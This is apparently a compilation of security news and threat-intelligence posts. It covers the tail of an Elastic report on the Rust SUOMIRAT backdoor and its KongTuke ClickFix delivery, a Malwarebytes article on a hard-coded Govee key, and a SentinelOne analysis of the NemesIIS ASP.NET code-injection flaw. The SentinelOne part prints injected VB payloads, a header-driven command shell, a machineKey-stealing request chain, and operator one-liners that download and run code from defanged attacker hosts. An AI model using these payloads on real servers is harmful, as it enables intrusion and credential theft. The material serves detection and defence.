+Network connections based on extensions in command line
+
+FROM logs-endpoint.events.network-*| WHERE process.name == "vclreg.exe" AND (TO_LOWER(process.command_line) LIKE "*bpl*" OR TO_LOWER(process.command_line) LIKE "*dat*")
+
+File modifications to debug file
+
+FROM logs-endpoint.events.file-* | WHERE event.category == "file" AND event.action == "modification" AND file.name: "v.txt"
+
+Observables and indicators of compromise
+
+This research discusses the following observables:
+
+| Observable | Type | Name | Reference | | :---- | :---- | :---- | :---- | | 2e6d1fbb7b63f4f284931d61a4fe8d7ca796812d14350289e5cab82e9862b48f | SHA-256 | vclimg370.bpl | SUOMIRAT | | 8232e7c54717dd64532a0942a2e16d59c9713ba73ad4028922b039527515d0b1 | SHA-256 | vclimg370.bpl | SUOMIRAT | | 182464195b349309998c3eb07ae16e5fcaa12867f16089c6d946880c9a3ea87c | SHA-256 | vclimg370.bpl | SUOMIRAT | | ed3c5de5a9a9a3082b3e66d3138e866d26435b3a9eb518ebc05d4242ea77cfa0 | SHA-256 | vclimg370.bpl | SUOMIRAT | | cc35a8c69dec2140c8df50c95ba3b0faa2b83e794846c067265f619966086372 | SHA-256 | | Batch file | | 84b732858159de26ba44b079870cdea0e90583c0165e85a840108ec8039ed775 | SHA-256 | | Batch file | | 101415ccdb892b1d2b567fc719afc063f7844ca517a919a2452989b74f138b1e | SHA-256 | | Batch file | | 0a24f3799389010ffe3dccbca13fa9d4a91c429d1e7db5f25a9293263d546dc5 | SHA-256 | | Batch file | | aa0507d4629f1d74a13bc9b78d486322b9ede87c48d925bff6c4044589e8d43a | SHA-256 | | Batch file | | 0fa6f0913269fa1390ec1ee288d023b336c2d87ba0b1c06cc5806ae39931ed81 | SHA-256 | | Batch file | | 8b2658a47e119be434d91ef43784de82426265541f871adf2d28f03a1f3418ce | SHA-256 | | KongTuke JavaScript loader | | cdnbox7258[.]com | domain-name | | SUOMIRAT C2 | | syncjob4080[.]com | domain-name | | SUOMIRAT C2 | | webupdate6281[.]net | domain-name | | SUOMIRAT C2 | | authmail8781[.]net | domain-name | | SUOMIRAT C2 |
+
+References
+
+https\://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-08-12-ClickFix-Campaign-Abuses-Mozilla-Firefox-Binary.txt
+
+https\://ohey.ca/research/kongtuke-canada-dry-clickfix/
+
+https\://kbourdakos.gr/articles/supply-chain-clickfix-rotating-c2-wordpress-backdoor.html
+
+https\://www.ibm.com/think/x-force/interlock-and-rhysida-within-the-ransonware-ecosystem
+
+Appendix
+
+Mutex algorithm
+
+def modified_fnv1a_64(data: bytes) -> int: h = 0xCBF29CE484222325 prime = 0x100000001B3 for b in data: h = b ^ ((prime * h) & 0xFFFFFFFFFFFFFFFF) return h data = b"suomi_com_guard_" + "DESKTOP-QV4TDIE".encode('utf-16-le') print(f"{modified_fnv1a_64(data):016x}") eca492c96f13c401
+
+### [New Rust-Based SUOMIRAT Backdoor With Worming Capabilities Deployed via ClickFix Attacks](https://thehackernews.com/2026/12/new-rust-based-suomirat-backdoor-with.html)
+2026-12-18 · The Hacker News
+Evidence: press · 10 sources · full text
+
+> " The activity is being tracked by Elastic under the moniker REF1732, describing the malware as an evolution of a DLL artifact that Palo Alto Networks Unit 42 first documented...
+
+ClickFix social engineering lures served on compromised WordPress sites and delivered via the KongTuke traffic distribution system (TDS) are being used to deploy a new Rust-based backdoor called SUOMIRAT.
+
+"SUOMIRAT is delivered as a malicious loader DLL that decrypts, decompresses, and manually maps an embedded Rust agent into memory," Elastic Security Labs researchers Daniel Stepanic and Jia Yu Chan wrote in a technical report shared with The Hacker News.
+
+"Observed samples abuse a legitimately signed Embarcadero binary as the host executable that runs the loader DLL."
+
+The activity is being tracked by Elastic under the moniker REF1732, describing the malware as an evolution of a DLL artifact that Palo Alto Networks Unit 42 first documented in August 2026 as being distributed using ClickFix attacks and launched via DLL sideloading ("mozglue.dll") using legitimate signed Mozilla Firefox binaries ("plugin-container.exe").
+
+The malware is designed to facilitate browser profile manipulation and command-and-control (C2) agent communication, as well as install a watchdog component that spawns and manages child processes, while configuring them to spoof their parent process.
+
+Notably, it creates mutexes called "suomi_com_guard_" and "suomi_wd_guard_" prefixed to the computer name to ensure that one instance of the malware is running at any given point in time.
+
+SUOMIRAT improves upon its predecessor by incorporating new capabilities, such as a worming module, a persistence management framework, and a Node.js monitoring component. The latest attacks also abuse a legitimately signed Embarcadero binary to sideload the rogue DLL.
+
+What's more, the surveillance component appears to monitor running processes for implants related to NodeSnake and Interlock RAT, both of which are malware families associated with an extortion threat actor tracked by IBM X-Force as Hive0163. It's worth noting that both NodeSnake and Interlock RAT have been delivered via ClickFix lures, with the hacking crew known to rely on SocGholish and KongTuke for initial access.
+
+"Our research into SUOMIRAT illustrates how quickly a previously undocumented malware can evolve in a short period of time," Stepanic, principal security research engineer, said in a statement shared with The Hacker News.
+
+"Within several months of its first appearance in ClickFix campaigns, the family branched out developing new features that include a persistence management framework, worming capability, and their own Node.js monitoring tied to NodeSnake / Interlock RAT. These additions suggest continued development around specific operational requirements."
+
+The attack chain begins with KongTuke delivering ClickFix lures through compromised WordPress sites. KongTuke is the name given to a TDS that has pivoted from fake browser updates to ClickFix lures on infected websites. The kit is designed to fingerprint each visitor before loading the ClickFix element.
+
+According to research published by KKAA Solutions in October 2026, the WordPress sites are compromised by means of a supply chain attack, where the threat actors alter JavaScript files served by a trusted widget provider to inject malware that serves the ClickFix lure and checks if the visitor is currently logged in as a WordPress administrator.
+
+If so, it abuses that elevated access to install a malicious plugin ("wmedia-optimizer") that can inject arbitrary JavaScript code into every visitor's browser, set up persistence by copying itself to the must-use plugin directory, and hide its presence from the site owner.
+
+The end goal of the attack is to compromise WordPress sites and install malware that contacts an external server to fetch KongTuke JavaScript from a Base64-encoded URL that can show a ClickFix overlay, conduct credential theft, and other malicious activity.
+
+"Depending on the implant, the browser either loads JavaScript directly from an external delivery host or retrieves it through a first-party path such as /asset-cache/fjs," Elastic said. "In the latter case, the compromised website proxies requests to the adversary's infrastructure, making the malicious content appear to originate from the infected site."
+
+The ClickFix paste-and-run commands initiated through this chain follow a three-step process to fetch and run the malware from attacker-controlled infrastructure -
+
+Retrieve a bootstrap batch script from the "/ue/c/<identifier>" route
+
+The bootstrap script then retrieves two payloads using curl -
+
+A benign, legitimate executable from the "/ue/x/<identifier>" route
+
+The SUOMIRAT payload from the "/ue/b/<identifier>" route
+
+The resulting architecture places KongTuke as the delivery vehicle responsible for launching SUOMIRAT, which then acts as a persistent backdoor focused on executing additional tooling, including MintsLoader.
+
+SUOMIRAT features a loader and an agent. The loader reads its configuration from a set of runtime environment variables, including the campaign token and the C2 host. In the absence of a valid configuration, it uses a domain generation algorithm (DGA) to initiate C2 communication and launch the malware.
+
+"SUOMIRAT uses environment variables to control execution modes; when SUOMI_WORKER=1 is set, child processes enter a small task execution loop rather than initializing as a full C2 agent," Elastic said. "The runtime environment variables SUOMI_AGENT and SUOMI_BROWSER identify the execution role and control the loader behavior."
+
+The execution modes are listed below -
+
+SUOMI_AGENT=1 - Unpacks and starts the embedded agent in the current process
+
+SUOMI_BROWSER=1 - Creates a new suspended headless browser and runs the agent inside the browser process
+
+When neither flag is enabled - Enters the child-process watchdog
+
+Once launched, SUOMIRAT fingerprints the host and communicates with its C2 server using WinHTTP to fetch tasks, execute them, and return the results to the server. The supported task types are as follows -
+
+cmd / shell, to execute command and shell operations
+
+powershell, to execute PowerShell commands
+
+exec, to create a Windows process using CreateProcessW
+
+file, to perform file operations
+
+screenshot, to take screenshots
+
+bof, to load and run a Beacon Object File (COFF)
+
+worm, to run network reconnaissance, enumerate SMB-reachable hosts, and conduct Active Directory discovery, stage the payload on a writable share, and modify existing scripts matching specific extensions (.bat, .cmd, .ps1, .vbs, .vbe, .js, and .jse) to invoke the malware
+
+persist, to install persistence from different options (Startup folder, scheduled task, and Group Policy)
+
+persist_remove, to remove persistence
+
+While there is no indication of the use of the worm functionality in Elastic's telemetry, the mere presence of the feature indicates that the threat actors are looking to expand the scope of their infection within compromised networks.
+
+"The worm module stands out as a unique capability, not often seen in commodity malware," Elastic said. "The feature is operator-driven by a dedicated task, meaning it does not execute automatically on infection."
+
+"SUOMIRAT's worm module provides significant lateral movement capabilities. A single operator task can initiate host and share discovery, file staging, and the creation of Startup launchers or modifications to existing scripts, positioning SUOMIRAT to execute on additional hosts when permissions and network connectivity allow."
+
+Elastic said it registered three sinkhole domains based on the DGA algorithm used by the malware on December 1, 2026, detecting beacon traffic from 170 unique IP addresses across 10 countries, including Canada, China, Colombia, France, Germany, Indonesia, Sweden, Switzerland, the U.K., and the U.S. Identified verticals span education, government, residential broadband, telecommunications, and cloud services.
+
+"One notable characteristic in REF1732 is that KongTuke's payload delivery domains and SUOMIRAT’s DGA-generated C2 domains share the same generation scheme," Stepanic said.
+
+"This infrastructure overlap suggests a single operator controls both the delivery layer and the backdoor, rather than a traditional initial access broker model where access is sold to a separate party. It also creates this unusually high-leverage disruption opportunity that we personally observed when sinkholing the DGA domains, doing so simultaneously affected new payload delivery and existing C2 sessions."
+
+### [A not-so-secret key exposed every Govee smart device on the planet](https://www.malwarebytes.com/blog/bugs/2026/12/a-not-so-secret-key-exposed-every-govee-smart-device-on-the-planet)
+2026-12-18 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> Govee says it has found no evidence that anyone exploited the flaws
+
+.kadence-column499827_016182-c9 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column499827_016182-c9 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column499827_016182-c9 > .kt-inside-inner-col{flex-direction:column;}.kadence-column499827_016182-c9 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column499827_016182-c9 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column499827_016182-c9 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column499827_016182-c9{position:relative;}@media all and (max-width: 1024px){.kadence-column499827_016182-c9 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column499827_016182-c9 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
+
+In this article
+
+A flaw exposed 37 million Govee devices, including lights, kettles, and water timers, to remote takeover
+
+The secret key, a code used to verify users’ login sessions, was simply the name of Govee’s app
+
+Govee has fixed the most serious flaws and found no evidence of exploitation
+
+Check who has access to your devices and install updates
+
+A security researcher says he could have taken over every Govee smart device in the world. The cause was a secret key that was simply the name of the company’s app.
+
+Sammy Azdoufal, a Barcelona-based researcher who calls himself an “accidental hacker” found the flaw. The Verge talked to Azdoufal, tested his claim, and reported on his findings. The “secret” that unlocked everything was the string “GoveeHome,” the app’s name, hard-coded as a symmetric key. In his words:
+
+“Even a 14-year-old kid can find this one.”
+
+Azdoufal showed the flaw to two Verge writers. From Spain, he spelled out “I See You” on a colleague’s backyard lights and switched off her outdoor lighting. He turned on a Govee kettle, though its built-in safety feature prevented it from boiling dry. He also activated a water timer at the writer’s house. He worked out one writer’s address almost to the meter from the location data Govee’s cloud service keeps for sunrise and sunset schedules. He did all this by silently “sharing” their devices with his own account, and neither writer got a notification.
+
+Azdoufal says he could have accessed 37 million devices and collected 14.7 million email addresses. He also says an insecure password reset process would have let him take over accounts. Govee says it has found no evidence that anyone exploited the flaws. It fixed the root cause within three days and most of the critical security issues within another nine days. It has published security advisories, including CVE-2026-127225 and CVE-2026-127226. The remaining fixes are due by the end of Q1 2027. Govee called the key an “oversight in our development process.”
+
+The company told 9to5Mac:
+
+“We take these findings seriously. From the outset, we prioritized addressing the most pressing security issues. These issues have now been resolved through improvements to account authentication, password reset verification, and additional security hardening across certain applications and cloud services. To date, we have found no evidence that these vulnerabilities have been exploited or that customer data has been accessed without authorization. As we work through the remaining findings, we will continue to strengthen our overall security.”
+
+Keeping smart devices in check
+
+You can’t fix a vendor’s cloud service, but you can take steps to reduce your risk:
+
+Check sharing lists. Open each smart home app and look for guests or shared users you don’t recognize. Remove them.
+
+Update apps and firmware. Install Govee’s updates as they arrive.
+
+Secure the account. Use a unique password and turn on two-factor authentication where it’s offered.
+
+Treat location as sensitive. Turn off precise location in smart home apps if schedules still work without it.
+
+Protect high-risk devices. Choose devices such as kettles, heaters, and hose timers with built-in safety features. Avoid running them unattended.
+
+Segment and prune. If possible, keep smart devices on a separate guest Wi-Fi network. Delete accounts and remove devices you no longer use.
+
+Weigh the need. Ask whether each device really needs cloud access.
+
+Mistakes like a hard-coded key show that “smart” often means “connected to someone else’s server.” Keep that in mind when you decide what to plug in.
+
+Browse like no one’s watching.
+
+Malwarebytes Privacy VPN encrypts your connection and never logs what you do, so the next story you read doesn’t have to feel personal. Try it free →
+
+### [NemesIIS: From One HTTP Request to Stolen Machine Keys](https://www.sentinelone.com/blog/nemesiis-from-one-http-request-to-stolen-machine-keys/)
+2026-12-18 · SentinelOne Blog · SentinelOne
+Evidence: first-party · single source · full text
+
+> Exploitation in the wild was reported the day after the fix was released
+
+NemesIIS (CVE-2026-142748) is a code injection flaw in ASP.NET runtime compilation. One unauthenticated HTTP request is enough to get attacker-supplied Visual Basic compiled into a page and executed inside the IIS worker process, w3wp.exe, on a stock IIS install. Exploitation in the wild was reported the day after the fix was released.
+
+This blog post is a detailed, technical companion to Detecting NemesIIS Flaw: How SentinelOne Protects Against Unauthenticated Requests Running Code on IIS Servers. It follows an attack from the request to what comes after it.
+
+We start with how the injection works, then take apart the compiled assemblies the exploit leaves on disk, including a thirteen-request chain that lifts ASP.NET machine keys from an Exchange server without spawning a command shell.
+
+From there, we cover the command harness operators use and what they do with it: from staging payloads and stealing keys and secrets to dropping web shells, escalating to SYSTEM, and moving toward the domain. Remediation guidance and indicators of compromise can be found at the end of this post. Everything described in this blog is detected by SentinelOne, either statically or behaviorally. This includes all samples we analyzed, as well as the post-exploitation behavior listed therein.
+
+How the Exploit Works
+
+NemesIIS is a code injection in ASP.NET runtime compilation. One crafted, unauthenticated HTTP request gets Visual Basic code compiled into a page and runs inside w3wp.exe.
+
+The request
+
+Unicode quotation marks and line separators in the URL path (%E2%80%9C, %E2%80%9D, %EF%BC%82, %E2%80%A8).
+
+The path is padded past 260 characters to reach a weaker traversal check.
+
+Cookieless session tokens such as /(S(...))/ reach compressed .aspx files under Windows\WinSxS, so a stock IIS install with ASP.NET enabled is exploitable, provided the site is on the same drive as the Windows directory.
+
+No credentials are needed.
+
+The injection
+
+ASP.NET compiles the page and writes its virtual path into an #ExternalSource("<virtual path>", <line>) directive in the generated VB source.
+
+The crafted path closes that directive and adds a line break. CR, LF, U+2028 and U+2029 all count as line breaks for the VB compiler.
+
+The injected VB ends the current method and adds its own code, either in a Shared Sub New (a static constructor) or inline. In the samples we recovered it sets a response header, runs a command through WScript.Shell or reads machine key material.
+
+When ASP.NET loads the page, the injected code runs inside w3wp.exe as the application pool identity (usually IIS APPPOOL\DefaultAppPool on a stock site; Exchange application pools run as LocalSystem), so every command that follows is a child of w3wp.exe.
+
+The compiled assembly stays in Temporary ASP.NET Files.
+
+Affected versions
+
+Vulnerable: ASP.NET on .NET Framework 3.5 and 4.6.2 through 4.8.1, where the application uses runtime compilation. The exploit route documented by VulnCheck also needs legacy path handling, which is on when httpRuntime targetFramework is missing or set to 4.6.1 or lower.
+
+Operating systems: Windows 10, Windows 11 and Windows Server 2016 through 2025. Windows Server 2012 and 2012 R2 are out of support and not in Microsoft's advisory, but Searchlight Cyber reports 2012 as vulnerable and we see exploitation on 2012 R2 hosts, for which Microsoft lists no fix.
+
+Exploitable by default: stock IIS (with ASP.NET enabled) and stock WSUS installs. We also see Exchange OWA (/Owa/popout.aspx) and RD Web Access application pools targeted.
+
+Not affected: .NET 5 and later, and .NET Core.
+
+Timeline: reported December 2 by Searchlight Cyber and OpenAI; fixed December 8, 2026. A separate IIS flaw, CVE-2026-105519, was fixed out of band on December 10 and needs its own patch.
+
+Compiled Exploit Assemblies
+
+Each successful request leaves a compiled page assembly in Temporary ASP.NET Files. The ones we analysed are PE32 (AnyCPU) .NET 4 DLLs of 8.7 to 15.4 KB, named App_Web_<page>.aspx.<hash>.<random>.dll. The PE timestamp is the compile time on the victim, so each file dates one exploit request.
+
+The injected path inside the binary
+
+The injected path survives twice in every assembly. The user-string heap holds it verbatim, U+2028 separators included, as the argument to set_AppRelativeVirtualPath. ASP.NET also derives the page class name from the path, lowercased with other characters replaced by underscores, so every sample has a class named after its payload. For example, the name ___1___if_p_0_end_sub_shared_sub_new_..._default_aspx is a static signal that does not depend on the payload. With U+2028 shown as line breaks, the stock IIS variant decodes to:
+
+~/:",1)#If P=0End SubShared Sub NewDim r=HttpContext.Current.Responser.Headers("X-Marker")="<marker>"r.EndEnd SubSub R(__ctrl)#Const P=1#EndIf'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_<version>_none_<hash>/default.aspx
+
+The compiled IL bears this out: __BuildControlTree is left empty, the payload sits in the static constructor (.cctor) and the rest of the original method body lands in R. In source terms, ",1) closes the #ExternalSource directive ASP.NET opened; End Sub closes the enclosing method; Shared Sub New adds a static constructor; Sub R(__ctrl) opens a method that absorbs the rest of the original body; and the trailing apostrophe comments out the traversal part of the path. The #If P=0 ... #Const P=1 ... #EndIf pair looks like a compile-once guard. If the path is written into the generated source more than once, as the guard implies, the first copy compiles (an undefined conditional constant evaluates to 0) and sets P=1, and every later copy is dead code.
+
+A static constructor runs once per compiled type, so each new command needs a new path and a new compile. Command shells built within seconds of each other differ only in a six-hex path prefix, which fits that.
+
+Payload families
+
+The samples fall into the following three families:
+
+X-Marker probe: The variant shown above. It sets an X-Marker response header to a marker value (12 random letters in most samples) and ends the response, creating no process and writing no file. Some samples carry markers beginning with openvasvt, which points to the OpenVAS vulnerability scanner, so part of the probe volume is likely scanning rather than operator activity. The WinSxS component directory must be named exactly. We saw x86 versions 4.0.9696.16561, 4.0.14305.0, 4.0.15744.161 and 4.0.15806.0 and amd64 4.0.15912.0, and the same marker compiled against two versions two seconds apart, which suggests tools spray candidate versions.
+
+X-Cmd shell: The same wrapper with a different constructor body, which takes a command from a request header and returns its output:
+
+~/:",1)#If P=0End SubShared Sub NewDim c=HttpContext.CurrentDim r=c.ResponseDim o=CreateObject("WScript.Shell").Exec(c.Request.Headers("X-Cmd"))r.Write(o.StdOut.ReadAll())r.Flushr.EndEnd SubSub R(__ctrl)#Const P=1#EndIf'<6 hex>/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_<version>_none_<hash>/default.aspx
+
+The calls are late-bound, so the metadata shows Interaction.CreateObject and NewLateBinding.LateGet with the strings Exec, StdOut and ReadAll. None of the samples we analyzed are called Process.Start.
+
+Exchange OWA machineKey chain: Targets /Owa/popout.aspx and runs entirely inside w3wp.exe. It is the most capable of the three and is covered next.
+
+Exchange OWA machineKey chain
+
+Thirteen assemblies were compiled in 21 seconds, about one request every two seconds. Each request sets ETag: e89157c758888337 as its success marker, and state is carried between requests in HttpRuntime.Cache under keys with that prefix (shown as K below). In order, there is one statement per request:
+
+Cache("Kt")=GetType(System.Web.Configuration.MachineKeySection)Cache("Km")=Cache("Kt").GetMethod("GetApplicationConfig",40)Cache("Kc")=Cache("Km").Invoke(Nothing,New Object(){})Response.Write(Cache("Kc").ValidationKey)Response.Write(Cache("Kc").Validation.ToString())Response.Write(Cache("Kc").DecryptionKey)Response.Write(Cache("Kc").Decryption.ToString())Response.Write(Cache("Kc").CompatibilityMode.ToString())Response.Write(StringComparer.InvariantCultureIgnoreCase.GetHashCode(HttpRuntime.AppDomainAppVirtualPath).ToString("X8")) ... (HttpRuntime.AppDomainAppId)Response.BinaryWrite(GetType(HttpRuntime).GetField("s_autogenKeys",40).GetValue(Nothing))Response.Write(Web.Security.MachineKey.Encode(New Byte(){222,173,190,239},2))Response.Write(Web.Security.MachineKey.Encode(New Byte(){222,173,190,239},1))Response.Write(String.Join(Chr(124),Array.ConvertAll(System.Diagnostics.Process.GetProcesses(),Function(p) p.ProcessName)))
+
+The chain appears designed to collect what an attacker needs to rebuild the keys offline, even when they are auto-generated and isolated per application: the raw auto-generated buffer, the two hash modifiers used by IsolateApps and IsolateByAppId, the algorithms and the compatibility mode. The two MachineKey.Encode calls over DE AD BE EF give known outputs to check the reconstruction against. The last request lists running processes without spawning tasklist.
+
+The wrapper differs from the stock IIS one. The guard is inverted (#If Nq / #Else), the payload runs inline instead of in a static constructor, and stub types are declared so the rest of the generated page still compiles:
+
+~/X",1)#End ExternalSource#If Nq#ElseResponse.Write(HttpRuntime.Cache("e89157c758888337c").ValidationKey)Response.Headers("ETag")="e89157c758888337"Response.End()End Sub#Const Nq = TrueInterface Z1#ExternalSource("t/X",1)#End ExternalSourceProperty Profile() As System.Web.Profile.DefaultProfileProperty ApplicationInstance() As ASP.global_asaxEnd InterfaceReadOnly Property Context() As Z1GetReturn NothingEnd GetEnd PropertyClass ASP#ExternalSource("t/X",1)#End ExternalSourceClass global_asaxEnd ClassEnd ClassPrivate Sub R3(ByVal __ctrl As System.Web.UI.Control)#End If#ExternalSource("BBBBBBBB/... /... /... /... /... /Owa/popout.aspx
+
+The #ExternalSource("t/X",1) / #End ExternalSource pairs do nothing in VB. They appear at varying positions, each contributes one slash to the URL, and the longest path segment is between 241 and 248 characters in every sample from the chain. That is consistent with packing payload text against the HTTP.sys per-segment limit (UrlSegmentMaxLength, 260 characters by default).
+
+As nothing in this chain creates a child process, detections keyed on children of w3wp.exe do not see it. The remaining evidence is the compiled assembly and the vbc.exe compiled under w3wp.exe.
+
+Execution harness
+
+Most commands arrive in a wrapper that writes stdout and stderr to %TEMP% and appends a sentinel, so the operator can poll for completion and read the output back:
+
+"cmd" /c (<command>) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+
+Variants use per-run file names and sentinels:
+
+... > %TEMP%\oa201b3d3 2> %TEMP%\oa201b3d3e & echo NEMESIIS-END:a201b3d3>>%TEMP%\oa201b3d3... > %TEMP%\o 2> %TEMP%\e & echo NemesIISEND-9c1f>>%TEMP%\o... & echo NEMESIIS-EOF-81f3ac69>>%TEMP%\o... >> %TEMP%\o 2>> %TEMP%\e & echo ENDNMSS >> %TEMP%\o
+
+Validation commands are simpler and write to a fixed temp file:
+
+cmd.exe /c echo NEMESIIS-^CHK & whoami & hostname"C:\Windows\System32\cmd.exe" /c whoami > c:\windows\temp\KB2345.tmpcmd /c whoami > C:\Windows\Temp\nmsnuc77.txt 2>&1"C:\Windows\System32\cmd.exe" /c set /a 3252+9484 > C:\Temp\o_x404xy.txt 2>&1
+
+The arithmetic canary (set /a with random operands) confirms execution by checking for a known result. The caret in NEMESIIS-^CHK is consumed by cmd.exe, so the command line never contains NEMESIIS-CHK while the output does, a cheap way to dodge naive string matching. The spread of sentinels (NEMESIIS-END, NemesIISEND-9c1f, NEMESIIS-EOF-<hex>, ENDNMSS, __NEMESIIS_END__, plus leading tags such as NEMESIIS-HIT and NEMESIIS-EXEC:<hex>) points to several toolkits, or forks of a common one, rather than a single operator.
+
+Post-exploitation tradecraft
+
+Activity falls into two groups. The first is mass validation: operators confirm code execution with whoami, hostname and simple math checks, often writing the output to a temp file. This is most of the volume and looks automated.
+
+The second is a smaller set of hands-on operators who follow a consistent playbook once they have a shell under w3wp.exe. They pull payloads with certutil, curl or PowerShell, then steal the IIS machineKey and hunt for connection strings, cloud keys and private keys. The machineKey matters because it can give access that outlives the web shell.
+
+Some operators then kill security tooling, install a remote agent and set Run keys and scheduled tasks. We also see tunnelling into internal AD ports, a reverse shell and AnyDesk, which points to movement beyond the web server.
+
+Payload staging (T1105)
+
+Operators use living-off-the-land (LotL) binaries with fallbacks and explicit status markers:
+
+certutil -urlcache -f "hxxp://182[.]255[.]88[.]100/install-1.bat" "%TEMP%\i.bat" >nul & if not exist "%TEMP%\i.bat" powershell -nop -w hidden -c "(New-Object Net.WebClient).DownloadFile('hxxp://182[.]255[.]88[.]100/install-1.bat','%TEMP%\i.bat')" >nul & if exist "%TEMP%\i.bat" (echo NEMESIIS-DL:OK & "%TEMP%\i.bat" & echo NEMESIIS-RUN:OK) else (echo NEMESIIS-DL:FAIL)
+
+The most common single pattern is a UTF-16LE base64 -EncodedCommand that decodes to:
+
+[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; IEX(New-Object Net.WebClient).DownloadString('hxxp://45[.]86[.]68[.]64/1.ps1')
+
+Other delivery methods: curl with a renamed output (FinalNimAgent.exe saved and run as iis2.exe); Invoke-WebRequest saving msedge.exe as C:\Windows\Temp\svchost.exe; a DLL served with a .png extension and run with rundll32 (runtime.png saved as C:\Users\Public\Libraries\runtime.dll, export OAA7BD); and FTP scripted through ftp.exe -n -s:<script>.
+
+Other chains lean on public file hosts and tunnels: a file with a .dll extension from files[.]catbox[.]moe saved and run as C:\Windows\Temp\svchost.exe; payloads from pomf2[.]lain[.]la with a fallback to Pinggy tunnels (*.run.pinggy-free[.]link); n.exe pulled from a raw IP and run as zsvc.exe; and agents installed with bi.exe --install --self-delete and winint.exe.
+
+Where outbound HTTP is blocked, operators push binaries through the command channel itself. The PE is split into base64 chunks, each appended with echo|set /p= (which writes without a trailing newline), then reassembled and decoded:
+
+cmd /c (echo|set /p=TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAA...)>>"%TEMP%\cve.exe_0.b64"
+
+We saw this used for a custom remote access and lateral movement agent (101 chunks), GodPotato (13 chunks) and a loader (3 chunks). Scripts are delivered the same way in numbered parts (h150_p00.b64, h150_p01.b64 and so on) and decoded with certutil -decode or [Convert]::FromBase64String.
+
+One cluster stages its scripts on a shared file bin named for the campaign:
+
+One cluster stages its scripts on a shared file bin named for the campaign:powershell -nop -c "[Net.ServicePointManager]::SecurityProtocol=3072; iwr 'hxxps://filebin[.]net/nemesiis2026/r-03.ps1?download=1' -UserAgent 'curl/8.5.0' -OutFile C:\Windows\Temp\p.ps1 -UseBasicParsing; Start-Process powershell -ArgumentList '-nop','-w','hidden','-ep','bypass','-File','C:\Windows\Temp\p.ps1'; Start-Sleep -Seconds 8; dir C:\Windows\Temp\hdbnljaf*"
+
+The bin held more than two dozen scripts named <letter>-<nn>.ps1. The request spoofs curl as its user agent, and the trailing dir checks that the script dropped its payload.
+
+Encrypted staging bundle (T1027, T1574.001)
+
+The most elaborate staging we saw arrived as a PowerShell one-liner launched directly by w3wp.exe, with no cmd wrapper. It downloads an encrypted bundle from a pre-signed S3-style URL on t3[.]storage[.]dev (bucket nemesiis-f62f6eb1e096c9ef, object bundles/nemesIIS-<16 hex>.enc), verifies it and decrypts it in memory (condensed, key removed):
+
+function D($b,$k){ if($b.Length -lt 54 -or [Text.Encoding]::ASCII.GetString($b,0,5) -ne 'NEMB1'){throw 'bundle format'} $n=$b.Length-32 $h=New-Object Security.Cryptography.HMACSHA256; $h.Key=$k $t=$h.ComputeHash($b,0,$n) for($i=0;$i -lt 32;$i++){ if($t[$i] -ne $b[$n+$i]){throw 'bundle hmac'} } $iv=New-Object byte[] 16; [Array]::Copy($b,5,$iv,0,16) $a=New-Object Security.Cryptography.AesManaged; $a.Key=$k; $a.IV=$iv return ,$a.CreateDecryptor().TransformFinalBlock($b,21,$n-21)}
+
+The container is the magic NEMB1, a 16-byte IV, AES-CBC ciphertext and a trailing HMAC-SHA256, with one 32-byte key from the command line used for both. The plaintext is a ZIP, and the script carries its own ZIP local-header parser (stored and deflate entries only) instead of calling Expand-Archive. It then unpacks an HP diagnostics binary with three DLLs beside it, which looks like a sideload set:
+
+$d='C:\Windows\TEMP\nem-rat-staging-<32 hex>'foreach($n in @('hpdiags.exe','libxml2.dll','msvcp110.dll','msvcr110.dll')){Z $p ('hpdiags/'+$n) (Join-Path $d $n)}Write-Output 'NEMESIIS-BUNDLE-PAYLOAD-READY'
+
+The raw bundle is kept beside it as nem-rat-bundle-<32 hex>.enc. Earlier steps print NEMESIIS-DOWNLOAD-TRANSPORT-OK and NEMESIIS-BUNDLE-DECRYPT-OK, and the run ends with NEMESIIS-END:<16 hex>. The same server was triaged first with NEMESIIS-CPU=%NUMBER_OF_PROCESSORS% and NEMESIIS-WHO=.
+
+Suspected DLL sideloading (T1574.001)
+
+Several chains copy a legitimate signed binary to a user-writable folder and plant a DLL beside it:
+
+"cmd" /c (copy C:\Windows\System32\AppVShNotify.exe C:\Users\Public\Music\AppVShNotify.exe)
+
+Observed pairings include AppVShNotify.exe with sspicli.dll in C:\Users\Public\Music, gswin64c.exe with gsdll64.dll, psl.exe with libpsl-5.dll in C:\ProgramData, and JRService.exe with JRTools.dll in C:\Users\Public\Downloads.
+
+ASP.NET machineKey theft (T1552.001)
+
+The machineKey is the most valuable secret on an IIS server. With the validation and decryption keys an attacker can forge ViewState and authentication tickets, and can regain code execution through ViewState deserialization after the original flaw is patched. We saw several collection methods. The first reads key material through reflection from a PowerShell process, which is meant to also recover auto-generated keys that never appear in web.config:
+
+Add-Type -AssemblyName System.Web; $k=[System.Web.Configuration.WebConfigurationManager]::GetSection('system.web/machineKey'); $t=$k.GetType(); $f=[System.Reflection.BindingFlags]'NonPublic,Instance'; $v=$t.GetProperty('ValidationKeyInternal',$f).GetValue($k,$null); $d=$t.GetProperty('DecryptionKeyInternal',$f).GetValue($k,$null); 'validationKey=' + (($v|%{$_.ToString('X2')}) -join ''); ...
+
+Two others use built-in tooling. The AutoGenKeys registry values are DPAPI-protected, so that query alone does not yield usable keys:
+
+C:\Windows\System32\inetsrv\appcmd.exe list config /section:system.web/machineKeyreg query "HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys" /s
+
